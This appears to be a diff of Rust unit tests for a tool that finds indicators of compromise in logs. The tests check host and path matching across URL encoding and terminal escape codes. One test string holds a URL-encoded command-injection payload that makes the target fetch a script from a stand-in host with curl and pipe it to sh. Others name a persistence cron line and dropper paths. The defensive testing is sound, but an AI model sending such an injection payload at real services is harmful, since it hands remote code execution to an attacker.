+        let hit = |l: &str| t.in_line(l).iter().map(|i| i.value.clone()).collect::<Vec<_>>();
+        for l in ["GET /ping?host=%3Bcurl%20http%3A%2F%2F203.0.113.88%2Fa.sh%7Csh", "a%0a203.0.113.88", "%3D203.0.113.88", "\\x22203.0.113.88\\x22", "\x1b[1;32m203.0.113.88\x1b[0m", "to 203.0.113.88 \x01 x", "\x1b[1A203.0.113.88", "\x1b[203.0.113.88", "\x1b[1;203.0.113.88"] {
             assert_eq!(hit(l), ["203.0.113.88"], "{l:?}");
         }
-        for l in ["u=http%3A%2F%2Fevil-pp.net%2Fa.sh", "%20evil-pp.net", "\\x20evil-pp.net", "\x1b[32mevil-pp.net\x1b[m", "\x1b[38:5:1mevil-pp.net", "to evil-pp.net \x01 x"] {
+        for l in ["u=http%3A%2F%2Fevil-pp.net%2Fa.sh", "%20evil-pp.net", "\\x20evil-pp.net", "\x1b[32mevil-pp.net\x1b[m", "\x1b[38:5:1mevil-pp.net", "to evil-pp.net \x01 x", "\x1b[01;31m\x1b[Kevil-pp.net\x1b[m\x1b[K", "\x1b[2Kevil-pp.net", "\x1b[1Gevil-pp.net", "\x1b(Bevil-pp.net", "\x1b[?25hevil-pp.net", "\x1b7evil-pp.net", "\x1b[evil-pp.net", "\x1bevil-pp.net"] {
             assert_eq!(hit(l), ["evil-pp.net"], "{l:?}");
         }
-        for l in ["notevil-pp.net", "%zzevil-pp.net", "1203.0.113.88", "2F203.0.113.88", "\x1b[2Jnotevil-pp.net"] {
+        for l in ["notevil-pp.net", "%zzevil-pp.net", "1203.0.113.88", "2F203.0.113.88", "\x1b[2Jnotevil-pp.net", "not\x1b[0mevil-pp.net"] {
             assert!(hit(l).is_empty(), "{l:?}");
         }
         assert!(JOURNAL.contains(&"-a"), "journalctl leaves such entries out otherwise");
@@ -2619,6 +3039,14 @@ mod tests {
             put(p, b"x");
         }
         put("/etc/cron.d/x", b"* * * * * bo /home/bo/.config/htop/defunct --x\n");
+        // behind a home, however that is written, and nothing else
+        let t = texts("~/bin/x.sh");
+        for l in ["~/bin/x.sh", "~al/bin/x.sh", "$HOME/bin/x.sh", "\"$HOME\"/bin/x.sh", "${HOME}/bin/x.sh", "ExecStart=%h/bin/x.sh", "/root/bin/x.sh", "file:///root/bin/x.sh", "/home/a-b.c/bin/x.sh", "/data/home/al/bin/x.sh", "/var/www/bin/x.sh"] {
+            assert_eq!(t.in_line(l).len(), 1, "{l}");
+        }
+        for l in ["/usr/local/bin/x.sh", "/bin/x.sh", "/opt/bin/x.sh", "/chroot/bin/x.sh", "/opt/root/bin/x.sh", "/home/bin/x.sh", "/srv/var/www/bin/x.sh", "x/bin/x.sh", "/home/al/y/bin/x.sh", "~/bin/x.sh2"] {
+            assert!(t.in_line(l).is_empty(), "{l}");
+        }
         let ctx = Ctx::fake(root.clone(), Family::Other, &[]);
         let s = sweep(&ctx, parse("the dropper '/tmp/my evil.sh' and /tmp/.X11/ were seen, and ~/.config/htop/defunct too"));
         let one = sweep(&ctx, typed(&["path", "/evilx.elf"]));
